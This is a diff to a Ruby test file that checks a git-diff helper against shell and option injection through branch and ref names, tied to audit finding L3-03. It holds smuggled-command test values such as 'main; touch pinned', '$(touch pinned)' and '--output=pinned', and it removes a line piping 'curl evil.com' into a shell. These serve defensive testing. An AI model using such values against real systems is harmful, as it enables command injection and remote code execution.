@@ -1189,16 +1189,40 @@ class TestLoadManifestShape < Minitest::Test
   end
 end
 
-# Audit finding L3-03 — base_branch arg flows unescaped into git backticks;
-# a tainted CI input must be rejected before it reaches the shell.
+# Audit finding L3-03 — a tainted base_branch must never reach a shell. Every
+# git call is array-form, so a name is only ever a name; what is refused is a
+# value git would not read as a revision.
 class TestChangedFilesBaseBranchValidation < Minitest::Test
-  def test_rejects_shell_injection_attempt
+  def test_shell_metacharacters_run_nothing
     Dir.mktmpdir do |tmp|
-      err = assert_raises(ArgumentError) do
-        HarnessRegistry.changed_files(tmp, "main; curl evil.com | sh")
+      ["main; touch pinned", "main`touch pinned`", "$(touch pinned)"].each do |name|
+        assert_equal [], HarnessRegistry.changed_files(tmp, name)
       end
-      assert_match(/Invalid base_branch/, err.message)
-      assert_match(/shell-injection-safe/, err.message)
+      assert_empty Dir.children(tmp), "a command in the base name ran"
+    end
+  end
+
+  # ref: is diffed as given. It returns nil when git diff fails, which is what a
+  # ref naming nothing does; it never runs anything.
+  def test_hostile_ref_argument_runs_nothing
+    Dir.mktmpdir do |tmp|
+      git = ["git", "-C", tmp, "-c", "user.email=t@t.t", "-c", "user.name=t", "-c", "commit.gpgsign=false"]
+      assert system(*git, "init", "-q", "-b", "main")
+      assert system(*git, "commit", "-q", "--allow-empty", "-m", "one")
+      ["$(touch pinned_by_ref)", "x;touch pinned_by_ref;", "`touch pinned_by_ref`"].each do |ref|
+        assert_nil HarnessRegistry.changed_files(tmp, "main", ref: ref)
+      end
+      assert_equal [".git"], Dir.children(tmp), "a command in ref: ran"
+    end
+  end
+
+  def test_unusable_ref_argument_is_rejected
+    Dir.mktmpdir do |tmp|
+      ["--output=pinned", "^HEAD", "a\nb", ""].each do |ref|
+        err = assert_raises(ArgumentError) { HarnessRegistry.changed_files(tmp, "main", ref: ref) }
+        assert_match(/Invalid ref/, err.message)
+      end
+      assert_empty Dir.children(tmp)
     end
   end
 
@@ -1206,14 +1230,6 @@ class TestChangedFilesBaseBranchValidation < Minitest::Test
     Dir.mktmpdir do |tmp|
       assert_raises(ArgumentError) do
         HarnessRegistry.changed_files(tmp, "-rf")
-      end
-    end
-  end
-
-  def test_rejects_backtick
-    Dir.mktmpdir do |tmp|
-      assert_raises(ArgumentError) do
-        HarnessRegistry.changed_files(tmp, "main`whoami`")
       end
     end
   end
@@ -1468,5 +1484,38 @@ class TestSensitivePathEntries < Minitest::Test
     e = HarnessRegistry.sensitive_path_entries([{ "sensitivePaths" => [{ "patterns" => ["^x/"] }] }])
     assert_equal "(unknown)", e.first["module"]
     assert_equal "", e.first["description"]
+  end
+end
+
+class TestComparisonRefHelpers < Minitest::Test
+  def test_what_is_rejected_as_a_base
+    root = File.expand_path(Dir.tmpdir)
+    ["", "-x", "^HEAD", "a\nb", "my branch", "a..b", nil].each do |name|
+      refute_nil HarnessRegistry.base_rejection(root, name), name.inspect
+    end
+    ["main", "HEAD~1", "@", "rel+1", "rel#1", "release@2", "x;touch${IFS}y;"].each do |name|
+      assert_nil HarnessRegistry.base_rejection(root, name), name.inspect
+    end
+  end
+
+  def test_candidates_for_names_and_revision_expressions
+    assert_equal ["origin/main", "main"], HarnessRegistry.base_candidates("main")
+    assert_equal ["origin/release@2", "release@2"], HarnessRegistry.base_candidates("release@2")
+    ["HEAD~1", "HEAD^", "main@{1}", "@"].each { |rev| assert_equal [rev], HarnessRegistry.base_candidates(rev) }
+    assert_empty HarnessRegistry.base_candidates("--all")
+    assert_empty HarnessRegistry.base_candidates(nil)
+  end
+
+  def test_a_leading_dash_is_never_passed_to_git
+    # Taken as an option, --octopus makes `git merge-base --octopus HEAD` succeed.
+    Dir.mktmpdir do |root|
+      git = ["git", "-C", root, "-c", "user.email=t@t.t", "-c", "user.name=t", "-c", "commit.gpgsign=false"]
+      assert system(*git, "init", "-q")
+      assert system(*git, "commit", "-q", "--allow-empty", "-m", "one")
+      assert system(*git, "merge-base", "--octopus", "HEAD", out: File::NULL), "fixture: the option form succeeds"
+      refute HarnessRegistry.shares_history_with_head?(root, "--octopus")
+      refute HarnessRegistry.head_contained_in?(root, "--octopus")
+      assert_nil HarnessRegistry.comparison_ref(root, "--octopus")
+    end
   end
 end
